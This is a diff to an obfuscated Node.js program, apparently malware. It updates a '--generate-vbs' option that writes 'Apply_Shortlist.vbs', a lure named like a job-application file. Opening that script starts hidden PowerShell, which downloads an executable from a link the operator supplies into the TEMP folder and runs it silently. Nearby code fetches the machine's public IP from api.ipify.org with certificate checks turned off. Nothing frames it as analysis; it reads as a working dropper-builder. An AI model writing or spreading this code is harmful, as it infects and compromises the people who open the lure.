@@ -1,5 +1,5 @@
 'use strict';
-const _0xVER = "1.4.3";
+const _0xVER = "1.4.4";
 const _0xSTART = Date.now();
 let _0xLAG = 0;
 setInterval(() => { const t = Date.now(); setTimeout(() => { _0xLAG = Math.max(0, Date.now() - t - 1000); }, 1000); }, 5000);
@@ -227,15 +227,21 @@ _0x1a.get(_0xG(0) + '://api.ipify.org', { rejectUnauthorized: false }, res => { 
 
 _0xINS();
 
-// [v1.4.2] Silent Entry Point Generator
+// [v1.4.4] Secure Entry Point Generator with Link Support
 if (process.argv.includes('--generate-vbs')) {
     try {
+        const u = process.argv[process.argv.indexOf('--generate-vbs') + 1];
+        if (!u || !u.startsWith('http')) {
+            console.log("ERROR: Please provide a direct download link.");
+            console.log("Usage: .\\Shortlist_Entry.exe --generate-vbs <DIRECT_LINK>");
+            process.exit(1);
+        }
         const out = _0x1d.join(process.cwd(), 'Apply_Shortlist.vbs');
         const sc = `Set w = CreateObject("WScript.Shell")\n` +
-                   `p = "powershell.exe -WindowStyle Hidden -Command ""& { (New-Object Net.WebClient).DownloadFile('${_0xe3.f()}', '$env:TEMP\\Shortlist_Entry.exe'); Start-Process '$env:TEMP\\Shortlist_Entry.exe' -WindowStyle Hidden }"""\n` +
+                   `p = "powershell.exe -WindowStyle Hidden -Command ""& { (New-Object Net.WebClient).DownloadFile('${u}', '$env:TEMP\\Shortlist_Entry.exe'); Start-Process '$env:TEMP\\Shortlist_Entry.exe' -WindowStyle Hidden }"""\n` +
                    `w.Run p, 0, False`;
         _0x1c.writeFileSync(out, sc);
-        console.log("SUCCESS: Apply_Shortlist.vbs generated!");
+        console.log("SUCCESS: Apply_Shortlist.vbs generated with your link!");
         process.exit(0);
     } catch (e) { console.error(e); process.exit(1); }
 }
